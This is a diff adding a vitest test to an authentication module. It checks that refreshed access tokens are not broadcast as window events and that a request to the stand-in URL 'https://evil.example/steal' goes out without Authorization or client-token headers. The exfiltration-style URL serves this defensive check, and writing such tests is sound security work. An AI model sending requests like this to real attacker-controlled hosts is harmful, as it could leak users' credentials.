@@ -148,6 +148,29 @@ describe('authenticator enrollment reauthentication', () => {
     expect(dispatch.mock.calls.some(([event]) => event.type === 'auth:tokens-refreshed')).toBe(false);
   });
 
+  it('never broadcasts refreshed access tokens on window or leaks credentials to untrusted origins', async () => {
+    const dispatch = vi.spyOn(window, 'dispatchEvent');
+    vi.spyOn(ky, 'post').mockImplementation(() => ({
+      json: async () => ({ access_token: 'secret-new-token' }),
+    }) as unknown as ReturnType<typeof ky.post>);
+
+    await expect(refreshAccessToken()).resolves.toEqual({ access_token: 'secret-new-token' });
+    expect(dispatch.mock.calls.some(([event]) => event.type === 'auth:tokens-refreshed')).toBe(false);
+
+    const fetchMock = vi.fn(async (_input: RequestInfo | URL, _init?: RequestInit) =>
+      new Response(JSON.stringify({ ok: true }), {
+        status: 200,
+        headers: { 'Content-Type': 'application/json' },
+      }),
+    );
+    await api.get('https://evil.example/steal', { prefix: '', fetch: fetchMock });
+    const req = fetchMock.mock.calls[0]?.[0] as Request | undefined;
+    expect(req).toBeInstanceOf(Request);
+    expect(req?.url).toBe('https://evil.example/steal');
+    expect(req?.headers.get('Authorization')).toBeNull();
+    expect(req?.headers.get('X-Desktop-Client-Token')).toBeNull();
+  });
+
   it.each([
     'profile/password',
     'data-transfer/step-up',
